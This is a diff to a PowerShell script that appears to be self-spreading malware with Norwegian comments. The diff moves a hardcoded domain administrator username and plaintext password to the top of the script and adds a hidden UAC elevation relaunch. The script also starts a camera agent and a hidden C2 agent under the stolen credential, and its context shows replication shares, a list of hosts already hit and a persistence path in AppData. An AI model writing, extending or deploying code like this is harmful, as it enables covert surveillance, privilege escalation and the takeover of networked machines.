@@ -72,8 +72,25 @@ function Remove-LocalAndRemoteCopies {
     }
 }
 
+$selfPath        = [System.Diagnostics.Process]::GetCurrentProcess().MainModule.FileName
+$adminUName      = "NVIDIA\Administrator"
+$adminPassword   = "Superhemmelig123!"
 
-$selfPath     = [System.Diagnostics.Process]::GetCurrentProcess().MainModule.FileName
+$adminCredential = New-Object System.Management.Automation.PSCredential (
+    $adminUName,
+    (ConvertTo-SecureString $adminPassword -AsPlainText -Force)
+)
+
+# Sjekk om .exe-filen allerede kjører med fulle admin-rettigheter (UAC)
+$isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
+
+if (-not $isAdmin) {
+    $elevateCmd = "Start-Process -FilePath `'$selfPath`' -Verb RunAs"
+    
+    Start-Process powershell.exe -Credential $adminCredential -ArgumentList "-NoProfile -Command $elevateCmd" -WindowStyle Hidden
+    exit
+}
+
 $name         = [System.IO.Path]::GetFileName($selfPath)
 $shareName    = "rep_dir_$env:COMPUTERNAME"
 $sharePath    = "C:\$shareName"
@@ -86,12 +103,6 @@ $C2Path       = Join-Path -Path (Split-Path $selfPath -Parent) -ChildPath $C2Exe
 
 $afterRunC2ExeName = "bg_agent.exe"
 $afterRunC2Path    = "C:\Users\ADMINISTRATOR\AppData\Roaming\$afterRunC2ExeName"
-
-
-# Start local cam agent
-Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
-    CommandLine = $camPath
-} | Out-Null
 
 
 try {
@@ -116,12 +127,11 @@ try {
     $handledHostListPath = "$sharePath\handledHosts.txt"
     $handledHostsList    = @()
 
-    $adminUName      = "NVIDIA\Administrator"
-    $adminPassword   = "Superhemmelig123!"
-    $adminCredential = New-Object System.Management.Automation.PSCredential (
-        $adminUName,
-        (ConvertTo-SecureString $adminPassword -AsPlainText -Force)
-    )
+
+    # Start local cam agent
+    Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
+        CommandLine = $camPath
+    } | Out-Null
 
     # Start local C2 agent
     Start-Process -FilePath $C2Path -WindowStyle Hidden -Credential $adminCredential -ErrorAction SilentlyContinue
